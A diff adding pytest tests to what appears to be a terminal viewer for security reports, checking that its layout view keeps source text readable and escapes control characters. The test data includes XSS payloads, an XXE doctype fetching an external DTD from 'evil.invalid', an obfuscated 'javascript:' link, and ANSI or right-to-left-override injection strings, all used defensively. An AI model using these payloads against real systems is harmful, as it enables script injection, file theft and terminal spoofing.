@@ -246,3 +246,149 @@ def test_code_table_and_tight_list_do_not_get_internal_blank_rows(case):
 def test_information_and_body_panels_are_separated(case):
     out, _ = render(case, "TEXT")
     assert out.startswith("\n")  # A blank row separates stderr info from stdout body in a TTY.
+
+
+def flat(value):
+    """Undo borders and wrapping so folded text can be compared with its source."""
+    return "".join(char for char in value if char not in "│ \t\n")
+
+
+XXE = '<!DOCTYPE r [\n  <!ENTITY % d SYSTEM "http://evil.invalid/__a__.dtd">\n  %d;\n]>\n<r>&x;</r>'
+# (report body, source text that must still be readable in the terminal layout)
+LOSSLESS = {
+    "script": ("<script>alert(1)</script>", ["<script>alert(1)</script>"]),
+    "script_in_text": ("输入 <script>alert(1)</script> 后弹窗", ["<script>alert(1)</script>"]),
+    "img_onerror": ("<img src=x onerror=alert(1)>", ["<img src=x onerror=alert(1)>"]),
+    "bearer": ("Authorization: Bearer <token>", ["Bearer <token>"]),
+    "url_placeholder": ("请求 /users/<id>/role 接口", ["/users/<id>/role"]),
+    "generic": ("返回 List<String> 类型", ["List<String>"]),
+    "xxe": (XXE, XXE.splitlines()),
+    "details": (
+        "<details>\n<summary>展开</summary>\n\n**细节**\n\n</details>",
+        ["<details>", "<summary>展开</summary>", "细节", "</details>"],
+    ),
+    "comment": ("BEFORE\n\n<!-- 注释 COMMENT -->\n\nAFTER", ["<!-- 注释 COMMENT -->"]),
+    "inline_comment": ("BEFORE <!-- COMMENT --> AFTER", ["BEFORE <!-- COMMENT --> AFTER"]),
+    "table_br": ("| a | b |\n|---|---|\n| 1 | x<br>y |", ["x<br>y"]),
+    "html_is_not_markdown": (
+        '<p>__proto__ a*b*c</p>\n\n见 <a href="java&#115;cript:x" title="__t__">y</a>',
+        ["<p>__proto__ a*b*c</p>", '<a href="java&#115;cript:x" title="__t__">'],
+    ),
+    "unused_definitions": (
+        "## 参考资料\n\n[1]: https://a.invalid/__init__.py\n[2]: https://b.invalid/x 'T'",
+        ["[1]: https://a.invalid/__init__.py", "[2]: https://b.invalid/x 'T'"],
+    ),
+    "used_definition": (
+        "见 [公告][1]\n\n[1]: https://a.invalid/__init__.py",
+        ["公告 (https://a.invalid/__init__.py)", "[1]: https://a.invalid/__init__.py"],
+    ),
+    "extra_cells": ("| a | b |\n|---|---|\n| 1 | `id | base64` |", ["| 1 | `id | base64` |"]),
+    "extra_cells_in_quote": ("> | a | b |\n> |---|---|\n> | 1 | 2 | CELL-3 |", ["CELL-3"]),
+    "extra_cells_in_list": ("- x\n\n  | a | b |\n  |---|---|\n  | 1 | 2 | CELL-3 |", ["CELL-3"]),
+    "image": ("前 ![说明](img/poc.png) 后", ["前", "说明 (img/poc.png)", "后"]),
+    "image_no_alt": ("![](img/poc.png)", ["(img/poc.png)"]),
+    "image_non_ascii": ("![图](<./截图/步骤 1.png> '标题')", ['图 (./截图/步骤 1.png "标题")']),
+    "image_in_table": ("| a |\n|---|\n| ![说明](img/poc.png) |", ["说明 (img/poc.png)"]),
+    "image_in_link": ("[![说明](a.png)](https://a.invalid)", ["(a.png)", "(https://a.invalid)"]),
+    "link_title": ('[x](https://a.invalid/?q="中文" "TITLE")', ['?q="中文" "TITLE")']),
+    "fence_info": ("```GET /api/users/1 HTTP/1.1\nHost: x\n```", ["GET /api/users/1 HTTP/1.1"]),
+    "deep_list": ("\n".join("  " * i + f"- L{i}-END" for i in range(14)), ["L9-END", "L13-END"]),
+    "deep_quote": ("> " * 25 + "DEEP-END", ["DEEP-END"]),
+}
+
+
+@pytest.mark.parametrize("columns", [80, 160])
+@pytest.mark.parametrize("name", LOSSLESS)
+def test_pretty_keeps_every_source_construct(case, monkeypatch, name, columns):
+    text, expected = LOSSLESS[name]
+    monkeypatch.setenv("COLUMNS", str(columns))
+    set_body(case, text.encode())
+    result = invoke(case, "read", "--pretty")
+    assert result.exit_code == 0, result.output
+    body = flat(result.stdout)
+    # In document order: nothing may be hoisted out of its paragraph or table.
+    positions = [body.find(flat(item)) for item in expected]
+    assert -1 not in positions, (expected, result.stdout)
+    assert positions == sorted(positions)
+    assert all(cell_len(line) <= columns for line in result.output.splitlines())
+    for options in [(), ("--raw",)]:
+        assert invoke(case, "read", *options).stdout == text
+
+
+@pytest.mark.parametrize("suffix", [".html", ".HTM"])
+def test_html_report_is_shown_as_source(case, suffix):
+    html = "<!doctype html>\n<body>\n\n    <p>__proto__</p>\n\n<pre>a\n\nb *c* END</pre>\n</body>\n"
+    page = case[3].with_suffix(suffix)
+    page.write_text(html, encoding="utf-8")
+    fingerprint = test_va_reading.digest(page.read_bytes())
+    mutate(case, lambda data: data["materials"][0].update(path=str(page), sha256=fingerprint))
+    result = invoke(case, "read", "--pretty")
+    assert result.exit_code == 0 and "HTML 源码" in result.stdout
+    for line in html.splitlines():
+        assert flat(line) in flat(result.stdout)
+
+
+@pytest.mark.parametrize("terminal_width", [40, 80])
+def test_table_wider_than_the_page_falls_back_to_source(case, terminal_width):
+    head = "|" + "|".join(f"H{i}" for i in range(30)) + "|"
+    row = "|" + "|".join(f"值{i}" for i in range(30)) + "|"
+    out, _ = render(case, f"{head}\n{'|---' * 30}|\n{row}", terminal_width=terminal_width)
+    assert flat(row) in flat(out)
+
+
+@pytest.mark.parametrize("terminal_width", [40, 60, 80])
+def test_nested_content_is_not_squeezed_out(case, terminal_width):
+    for depth in range(1, 10):
+        lines = ["  " * i + f"- 层{i}" for i in range(depth)]
+        lines += ["", "  " * depth + "```text", "  " * depth + "中文代码结束", "  " * depth + "```"]
+        out, _ = render(case, "\n".join(lines), terminal_width=terminal_width)
+        assert "中文代码结束" in flat(out), depth
+
+
+def test_embedded_image_data_is_announced_not_dumped(case):
+    data = "data:image/png;base64," + "QUJD" * 5000
+    text = f"![截图]({data})\n\n![][i]\n\n<img src=\"{data}\">\n\n[i]: <{data}>\n"
+    out, _ = render(case, text)
+    assert "QUJD" * 100 not in flat(out) and len(out) < 10_000
+    assert out.count("data:image/png;base64,") == 4 and flat(out).count("共20000字符") == 4
+    for fallback in [f"| a |\n|---|\n| 1 | ![x]({data}) |", "> " * 25 + f"![x]({data})"]:
+        out, _ = render(case, fallback)
+        assert "QUJD" * 100 not in flat(out) and "共20000字符" in flat(out)
+    set_body(case, text.encode())
+    assert invoke(case, "read", "--raw").stdout == text
+
+
+def test_listed_definitions_do_not_repeat_their_marker(case):
+    out, _ = render(case, "- [1]: https://a.invalid\n- [2]: https://b.invalid\n\n> [3]: c")
+    assert [row for row in body_rows(out) if row] == [
+        "• [1]: https://a.invalid",
+        "• [2]: https://b.invalid",
+        "▌ [3]: c",
+        "▌",
+    ]
+
+
+def test_header_says_this_is_a_layout_view(case):
+    result = invoke(case, "read", "--pretty")
+    assert "这是排版视图" in result.stderr and "--raw" in result.stderr
+    assert "排版视图" not in invoke(case, "read", "--raw").output
+
+
+@pytest.mark.parametrize(
+    "text",
+    [
+        "<b title='\x1b]0;x\x07'>\u202e</b>",
+        "<!--\n\x1b[31m\u202e\n-->",
+        "![a\u202e](x&#x202e;\x1b.png '&#x202e;')",
+        "[x](https://a.invalid/&#x202e; '&#x202e;\x1b')",
+        "[1]: https://a.invalid/\u202e\x1b[31m",
+        "| a |\n|---|\n| 1 | \u202e\x1b[31m |",
+        "```x\u202e \x1b[31m\ncode\n```",
+    ],
+)
+def test_newly_visible_content_still_escapes_controls(case, text):
+    set_body(case, text.encode())
+    result = invoke(case, "read", "--pretty")
+    assert result.exit_code == 0
+    assert not set("\x1b\x07\u202e") & set(result.output)
+    assert r"\u202e" in flat(result.stdout)
